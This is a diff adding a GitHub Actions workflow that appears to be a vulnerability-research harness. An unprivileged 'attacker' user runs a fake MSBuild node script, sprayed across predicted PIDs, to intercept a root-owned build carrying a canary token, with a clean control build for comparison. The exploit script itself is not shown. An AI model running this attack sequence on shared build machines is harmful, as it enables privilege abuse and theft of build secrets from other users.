@@ -1,0 +1,43 @@
+name: R34 fake MSBuild node handshake
+on:
+  push:
+    branches:
+      - 'apex-r34-fakenode*'
+
+jobs:
+  fakenode:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Setup
+        shell: bash
+        run: |
+          set +e
+          sudo -n useradd -m -s /bin/bash attacker 2>/dev/null || true
+          cp probe/r34_fakenode.py /tmp/r34_fakenode.py; chmod 755 /tmp/r34_fakenode.py
+          sudo -n -H mkdir -p /root/r34
+          sudo -n -H env -u XDG_RUNTIME_DIR sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1; cd /root/r34 && dotnet new console -n A --force >/dev/null 2>&1; dotnet new console -n B --force >/dev/null 2>&1; dotnet new sln -n S --force >/dev/null 2>&1; dotnet sln S.slnx add A/A.csproj B/B.csproj >/dev/null 2>&1 || true'
+          true
+      - name: Control build (clean)
+        shell: bash
+        run: |
+          set +e
+          timeout -k 5 120 sudo -n -H env -u XDG_RUNTIME_DIR sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1 MSBUILDUSESERVER=1; cd /root/r34 && dotnet build S.slnx -m:2 -nodeReuse:true -v:m >/tmp/r34-ctrl.log 2>&1; echo CONTROL_RC=$?'
+          sudo -n -H env -u XDG_RUNTIME_DIR sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1; dotnet build-server shutdown >/dev/null 2>&1; true'
+      - name: Fake node spray + root build
+        shell: bash
+        run: |
+          set +e
+          sudo -n rm -f /tmp/r34-fakenode.log
+          START=$(( $(ls /proc | grep -E '^[0-9]+$' | sort -n | tail -1) + 1 ))
+          echo "spray start=$START"
+          sudo -n -u attacker env -u XDG_RUNTIME_DIR nohup python3 /tmp/r34_fakenode.py "$START" 4000 120 >/tmp/r34-fakenode-stdout.txt 2>&1 &
+          sleep 4
+          timeout -k 5 150 sudo -n -H env -u XDG_RUNTIME_DIR sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1 MSBUILDUSESERVER=1 APEX_CANARY=APEX-L34-BUILD-TOKEN; cd /root/r34 && dotnet build S.slnx -m:2 -nodeReuse:true -v:m >/tmp/r34-attack2.log 2>&1; echo ATTACK_RC=$?'
+          sleep 4
+          echo '--- fake node log (accept/handshake/data) ---'
+          sudo -n grep -aE 'LISTENING|ACCEPT |HANDSHAKE|REPLIED_EOS|DATA |CLOSED_DURING|ERR |DONE' /tmp/r34-fakenode.log 2>/dev/null | head -40 || true
+          echo '--- attack build log tail ---'
+          sudo -n tail -6 /tmp/r34-attack2.log 2>/dev/null || true
+          sudo -n -H env -u XDG_RUNTIME_DIR sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1; dotnet build-server shutdown >/dev/null 2>&1; true'
+          true
